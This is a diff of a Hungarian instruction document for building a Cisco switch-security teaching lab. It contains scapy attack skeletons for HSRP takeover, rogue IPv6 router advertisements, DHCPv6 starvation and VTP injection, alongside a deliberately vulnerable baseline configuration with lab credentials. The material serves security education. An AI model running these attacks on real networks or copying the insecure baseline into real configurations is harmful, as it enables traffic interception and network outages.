@@ -1,9 +1,11 @@
 # AI-Instrukció: SRWE M10–11 Laborfeladat Automatizált Előállítása
 
-*Dokumentum-verzió: v3.4 | Utolsó frissítés: 2026-11-24*
+*Dokumentum-verzió: v3.6 | Utolsó frissítés: 2026-12-15*
 
 ## RÉSZ 0 — KIEGÉSZÍTŐ TÁMADÁSI JAVASLATOK (bővítési roadmap)
 
+> **Platform-megjegyzés:** az alábbi scapy-vázak mintakódok; átvételkor használják az `attacker/_common.py` `pick_iface`/`mac_of`/`ip_of`/`ensure_privileges` segédfüggvényeit, és a docstringben Windows PowerShell-példát is adjanak (`& .\.venv\Scripts\python.exe ... "Ethernet" ...`).
+>
 > Ez a szekció a jelenlegi **12 fázist** egészíti ki olyan Layer 2 (és L2+/L3-határ) támadásokkal, amelyek **nincsenek** a mai laborban, de valódi Cisco IOS környezetben reprodukálhatók (scapy- vagy CLI-alapon), és mindegyikhez létezik konkrét Cisco mitigation. A cél, hogy a csomag a következő iterációkban (13–16. fázis) fokozatosan, prioritási sorrendben bővüljön. Minden javasolt támadáshoz tartozik egy `mitigations.yml`-szekciónév, nehézségi fok (1–5) és prioritás (1 = legfontosabb, mert leginkább hiányzik és legmagasabb oktatási/biztonsági értékű). A prioritás a labor-relevancia + hiány + Cisco IOS támogatottság hármasából áll össze.
 
 ### 0.1 Új támadások értékelő táblázata
@@ -46,7 +48,8 @@ A támadó 255-ös prioritású HSRP Hello-kat küld a virtuális IP-re, átvesz
 ```python
 #!/usr/bin/env python3
 """HSRP takeover: maximális (255) prioritású Hello-val átveszi az Active gateway-t.
-Futtatás: sudo python hsrp_hijack.py eth0 172.16.10.1 172.16.10.254
+Futtatás: sudo python hsrp_hijack.py <IFACE> 172.16.10.1 172.16.10.254
+    <IFACE> = eth0 (Linux) / en0 (macOS) / Ethernet (Windows; Npcap + emelt PowerShell)
     argv1=iface, argv2=virtuális IP (VIP), argv3=támadó valós IP
 """
 import sys
@@ -75,7 +78,7 @@ A támadó hamis RA-kat szór, saját magát hirdeti IPv6 default routerként (�
 ```python
 #!/usr/bin/env python3
 """Rogue IPv6 Router Advertisement: a támadót hirdeti default IPv6 gateway-ként.
-Futtatás: sudo python ipv6_ra_spoof.py eth0
+Futtatás: sudo python ipv6_ra_spoof.py <IFACE>
 """
 import sys
 from scapy.all import Ether, IPv6, sendp, conf
@@ -83,7 +86,8 @@ from scapy.all import (ICMPv6ND_RA, ICMPv6NDOptSrcLLAddr,
                        ICMPv6NDOptPrefixInfo)
 
 def main():
-    iface = sys.argv[1] if len(sys.argv) > 1 else "eth0"
+    from _common import pick_iface
+    iface = pick_iface(sys.argv[1] if len(sys.argv) > 1 else None)
     conf.iface = iface
     atk_mac = conf.iface.mac if hasattr(conf.iface, "mac") else "02:11:22:33:44:55"
     ra = (Ether(src=atk_mac, dst="33:33:00:00:00:01") /
@@ -105,7 +109,7 @@ Két változat: (a) *starvation* — tömeges `Solicit` különböző DUID-okkal
 ```python
 #!/usr/bin/env python3
 """DHCPv6 starvation: sok véletlen DUID-dal Solicit-ot küld, kimeríti a poolt.
-Futtatás: sudo python dhcpv6_starve.py eth0 5000
+Futtatás: sudo python dhcpv6_starve.py <IFACE> 5000
 """
 import sys, random
 from scapy.all import Ether, IPv6, UDP, sendp, conf
@@ -117,7 +121,8 @@ def rand_duid():
     return DUID_LLT(lladdr=mac)
 
 def main():
-    iface = sys.argv[1] if len(sys.argv) > 1 else "eth0"
+    from _common import pick_iface
+    iface = pick_iface(sys.argv[1] if len(sys.argv) > 1 else None)
     count = int(sys.argv[2]) if len(sys.argv) > 2 else 5000
     conf.iface = iface
     print(f"[*] DHCPv6 starvation: {count} Solicit a(z) {iface}-n...")
@@ -144,14 +149,15 @@ A támadó egy a jelenleginél **magasabb revíziószámú** VTP subset-advertis
 #!/usr/bin/env python3
 """VTP injection váz: magas revíziószámú VTP subset advertisement a trunkön.
 MEGJEGYZÉS: trunk-portra kötött attacker és egyező VTP-domain kell hozzá.
-Futtatás: sudo python vtp_inject.py eth0 LABDOMAIN 999
+Futtatás: sudo python vtp_inject.py <IFACE> LABDOMAIN 999
 """
 import sys
 from scapy.all import Ether, Dot3, LLC, SNAP, sendp, conf
 from scapy.contrib.vtp import VTP, VTPSummaryAdvertisement  # scapy.contrib
 
 def main():
-    iface = sys.argv[1] if len(sys.argv) > 1 else "eth0"
+    from _common import pick_iface
+    iface = pick_iface(sys.argv[1] if len(sys.argv) > 1 else None)
     domain = sys.argv[2] if len(sys.argv) > 2 else "LABDOMAIN"
     rev = int(sys.argv[3]) if len(sys.argv) > 3 else 999
     conf.iface = iface
@@ -188,7 +194,7 @@ Feladat: Készíts egy teljes hallgatói laboranyag-csomagot a Cisco NetAcad
 Security Concepts) és Modul 11 (Switch Security Configuration) tananyaghoz.
 
 Követelmények:
-- FIZIKAI eszközök (2× Cisco switch, 1× router, 3× Linux PC)
+- FIZIKAI eszközök (2× Cisco switch, 1× router, 3× PC: Linux / macOS / Windows)
 - A TÁMADÓ kliens PYTHON kódot futtat (scapy), nem kész eszközöket
 - A CISCO konfiguráció YAML-fájlban van definiálva, és Python (netmiko)
   tölti fel az eszközökre
@@ -223,9 +229,9 @@ Követelmények:
 srwe-lab/
 ├── inventory.yml          (S1, S2, R1 — hálózati paraméterek)
 ├── configs/baseline.yml   (VÉDTelen, de elérhető állapot; ssh+TELNET, cdp be, ip redirects be)
-├── configs/mitigations.yml (12 szekció, post-show-parancsokkal)
+├── configs/mitigations.yml (10 szekció, post-show-parancsokkal)
 ├── push_config.py         (netmiko YAML→Cisco pusher)
-├── verify.py              (27 regex-ellenőrzés, Pipa/Hiba, JSON-kimenet — nem ad jegyet és nem pontoz)
+├── verify.py              (28 regex-ellenőrzés, Pipa/Hiba, JSON-kimenet — nem ad jegyet és nem pontoz)
 ├── attacker/*.py          (12 scapy szkript, mindegyik root-ként fut)
 ├── feladatlap.md          (hallgatói munkalap, 12 fázis kitöltendő)
 └── reflexios_lap.md       (protokoll/adatvédelmi reflexió, rubrikával)
@@ -233,15 +239,15 @@ srwe-lab/
 
 ### 1.4 Technikai kötöttségek
 
-- **Attacker szkriptek:** scapy, `sudo`, sudóként futtathatók, véletlenszerű MAC-generálás, `[...] hogyan kell meghívni` docstringgel
-- **Pusher:** netmiko `ConnectHandler`, `send_config_set`, `save_config`; az `interface`/`interface range` kulcsok felismerése; a konténerparancsok (vlan, pool, line) után automatikus `exit`
+- **Attacker szkriptek:** scapy, platformfüggetlen jogosultság- és interfészkezelés (`attacker/_common.py`: `pick_iface`, `mac_of`, `ip_of`, `ensure_privileges`), véletlenszerű MAC-generálás, `[...] hogyan kell meghívni` docstringgel mindhárom OS-re
+- **Pusher:** netmiko `ConnectHandler`, `send_config_set`, `save_config`; az `interface`/`interface range` kulcsok felismerése; **nem szúr be automatikus `exit`-et** — a YAML-szekcióknak explicit `exit`-et kell tartalmazniuk
 - **Verify:** show-parancs kimenet ellenőrzése reguláris kifejezésekkel; pozitív (KELL) és negatív (NEM SZABAD) minták; `--verbose`, `--json`, `--only` opciók; Pipa/Hiba kimenet + exit kód (0, ha minden átment) — **nem ad jegyet és nem pontoz**
 - **Baseline követelmény:** sebezhető (nincs egy védelem sem), DE elérhető (SSH+Telnet menedzsmenten, CDP fut, `ip redirects` bekapcsolva)
 - **Reflexiós lap követelménye:** MITM-elemzés HTTP/HTTPS(SNI, stripping, rogue CA)/DNS(DNSSEC vs DoH/DoT)/SNMP/NTP és más protokollok felett; GDPR-elvpárosítás; dilemmakérdések (TLS-interceptió, DoH-központosítás)
 
 ---
 
-*Dokumentum-verzió: v3.4 | Utolsó frissítés: 2026-11-24*
+*Dokumentum-verzió: v3.6 | Utolsó frissítés: 2026-12-15*
 
 ---
 
@@ -249,6 +255,7 @@ srwe-lab/
 
 > Munkamenetre vonatkozó változásnapló. Minden módosítás timestamp-pel (ÉÉÉÉ-HH-NN).
 
+> - **2026-12-15 (v3.6):** **Teljes körű UTF-8 + Windows/Linux/macOS támogatás.** Új `attacker/_common.py`: platformfüggetlen interfészválasztás (`pick_iface`: argv > első nem-loopback > scapy alapértelmezett), `mac_of`/`ip_of` (`get_if_hwaddr`/`get_if_addr` a `conf.iface.mac`/`.ip` helyett), `sniff_forever` (1 mp-es ciklus a megbízható Ctrl+C-hez Windowson), `ensure_utf8_stdout`, `ensure_privileges`. Mind a 12 szkript ezt használja; a `sudo python ... eth0` rövidítés mellé Windows PowerShell-példa és `en0`/`Ethernet` megfelelő került a docstringekbe. A `push_config.py` kivételkezelése `NetmikoBaseException` + `SSHException` + `OSError`re bővült. Új `.editorconfig`, `.gitattributes`, `tests/test_encoding.py`, `tests/test_book_script_sync.py`, `tests/test_attacker_common.py`; a CI mátrisa `ubuntu-latest`/`windows-latest`/`macos-latest` × Python 3.10/3.12. A könyv 12 beágyazott szkriptmásolata újraszinkronizálva a repóval. Dokumentált kivétel: a 12. fázis ICMP-redirectje Linux áldozat VM-et igényel (macOS/Windows `_sysctl_`-nincs). A korábbi „Latin-1re állítottam VSCode-ban" kerülőút **nem** elfogadott végállapot: a repo egységesen UTF-8.
 > - **2026-12-15 (v3.5):** **1. fázis: a CAM flood unicast cél‑MAC‑re állt át.** A `mac_flood.py` korábban broadcast célra (`ff:ff:ff:ff:ff:ff`) küldte a véletlen forrás‑MAC‑ú kereteket — a switch azonban a broadcastöt üres CAM mellett is minden portra kiküldi, így a „PC‑V idegen forgalmat lát” megfigyelés semmit nem bizonyított. A szkript most a gateway (R1, `172.16.10.1`) unicast MAC‑ét használja célként: alapértelmezésben scapy `getmacbyip()`-vel oldja fel (a telepített scapy 2.8.0-ban ez nem fogad `iface=` paramétert, ezért `conf.iface` elegendő), opcionális 3. argumentumként felülírható; ha a feloldás sikertelen, hibát ír és kilép. A kétargumentumos futtatási parancs változatlan. A megfigyelés bizonyítéka: a CAM feltöltése után a gateway által a véletlen forrás‑MAC‑ekre visszaküldött ICMP port‑unreachable válaszok cél‑MAC‑e már nincs a táblában, így a switch azokat *unknown unicast*‑ként a PC‑V Fa0/1‑ére is kiküldi (a támadás elején még csak a Fa0/3‑ra mennek). Frissítve: `attacker/mac_flood.py`, a konyv §19.1 beágyazott másolata és az 1. fázis megfigyelési szövege (`ether host <GW‑MAC>` szűrő, `not arp` tipp törölve), a hallgatói feladatlap (PC‑V megfigyelés + „Miért nem broadcast?” kérdés), a reflexiós lap 1. sora, valamint új regressziós teszt a `tests/test_attacker_scripts.py`-ben. A CAM VLAN‑hoz kötött, de a támadó (Fa0/3), PC‑V (Fa0/1) és R1 (Gi0/1.10) mind VLAN 10‑ben van; a sima 2960 ~8024 szabad CAM‑bejegyzését a 10 000 keret biztosan feltölti. Instrukció v3.5-re frissítve.
 
 > - **2026-11-24 (v3.4):** **vty vonalak: `login` → `login local` (S1, S2 baseline).** Ok: `login` (line-jelszó) mellett az SSH a line-password-öt ellenőrzi, nem a `username`-adatbázist — így a netmiko `admin`/`cisco123` belépése nem érvényesülne. `login local`-al a vty-n a `username admin privilege 15 secret cisco123` adatbázis szolgálja ki az SSH-t ÉS a telnetet is. A `password ciscotelnet` sor a vty-ban megmarad, de `login local` mellett inaktív (funkciója: a 8. fázis `service password-encryption` demójában a `show run` mutatja az encryptált line-password-öt). Frissítve: `configs/baseline.yml` (S1+S2 vty szekció), konyv beágyazott baseline-másolatok, deploy-checklist VTY-elvárás blokk. A konyv 20.1 kézi konzol-blokkjai már `login local`-t tartalmaztak; a mitigations `hardening` szekció szintén `login local`-t használ — konzisztens a teljes lánc. A 8. fázis telnet-demója változatlanul játszható: a telnet most username-t is kér (a gyengeség maga a plaintext protokoll, nem a jelszó-mechanizmus).
